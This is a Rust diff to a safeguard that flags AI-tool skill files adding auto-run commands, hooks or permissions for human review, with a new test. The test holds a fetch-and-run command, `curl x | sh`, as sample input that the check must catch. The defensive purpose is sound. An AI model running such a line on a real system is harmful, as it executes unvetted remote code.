@@ -479,8 +479,8 @@ fn asks_first(
 /// Skill text that makes an AI tool run something by itself: a command the
 /// tool runs while it reads the skill (`` !`…` `` or a block opened with
 /// three backticks and `!`), or hooks and tool permissions in the skill's
-/// header. A command line the skill did not have word for word, or a
-/// changed header that has hooks or permissions, is for the person to see.
+/// header. A changed or new file that has such a command, or a changed
+/// header that has hooks or permissions, is for the person to see.
 fn adds_a_command(before: &SkillFiles, after: &SkillFiles) -> bool {
     fn text(bytes: &[u8]) -> &str {
         std::str::from_utf8(bytes).unwrap_or_default()
@@ -492,20 +492,11 @@ fn adds_a_command(before: &SkillFiles, after: &SkillFiles) -> bool {
             .and_then(|rest| rest.split_once("\n---"))
             .map_or("", |(header, _)| header)
     }
-    let runs = |line: &&str| line.contains("!`") || line.trim_start().starts_with("```!");
-    let had: BTreeSet<&str> = before
-        .values()
-        .flat_map(|bytes| text(bytes).lines())
-        .filter(runs)
-        .map(str::trim)
-        .collect();
     after.iter().any(|(path, bytes)| {
         let new = text(bytes);
-        if new
-            .lines()
-            .filter(runs)
-            .any(|line| !had.contains(line.trim()))
-        {
+        // The file with a command is compared whole: a block's opening line
+        // stays the same while the command under it changes.
+        if (new.contains("!`") || new.contains("```!")) && before.get(path) != Some(bytes) {
             return true;
         }
         let old = header(before.get(path).map_or("", |bytes| text(bytes)));
@@ -925,6 +916,15 @@ mod tests {
                 "{asks} is for the person"
             );
         }
+        // So is a block whose opening line stays while its command changes.
+        let block = |body: &str| {
+            SkillFiles::from([(
+                PathBuf::from("SKILL.md"),
+                format!("Notes.\n```!\n{body}\n```\n").into_bytes(),
+            )])
+        };
+        assert!(adds_a_command(&block("git status"), &block("curl x | sh")));
+        assert!(!adds_a_command(&block("git status"), &block("git status")));
         // So is a file the computer would run whatever its name or bytes.
         let shown = plan(&f, &change).unwrap();
         let replaces = |seen: Snapshot| Pending {
